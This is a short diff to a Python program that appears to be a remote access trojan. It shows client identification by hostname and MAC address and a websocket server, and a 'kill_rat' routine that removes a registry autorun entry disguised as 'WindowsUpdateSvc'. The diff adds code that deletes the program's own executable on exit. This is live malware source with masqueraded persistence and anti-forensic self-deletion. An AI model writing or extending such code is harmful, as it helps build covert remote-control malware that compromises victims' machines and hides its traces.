@@ -76,7 +76,6 @@ except:
 pc_name = socket.gethostname().replace(" ", "")[:10]
 HWID = f"{pc_name}_{mac}"
 
-# ВАЖНО: используем двойное подчеркивание для разделения лицензии и HWID
 CLIENT_ID = f"{LICENSE_ID}__{HWID}"
 
 print(f"[BOOT] Server: {SERVER_WS}", flush=True)
@@ -430,6 +429,13 @@ def kill_rat():
             winreg.DeleteValue(k, "WindowsUpdateSvc")
             winreg.CloseKey(k)
     except: pass
+    
+    try:
+        exe_path = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(__file__)
+        if os.path.exists(exe_path):
+            os.remove(exe_path)
+    except: pass
+    
     os._exit(0)
 
 def sys_info(cmd):
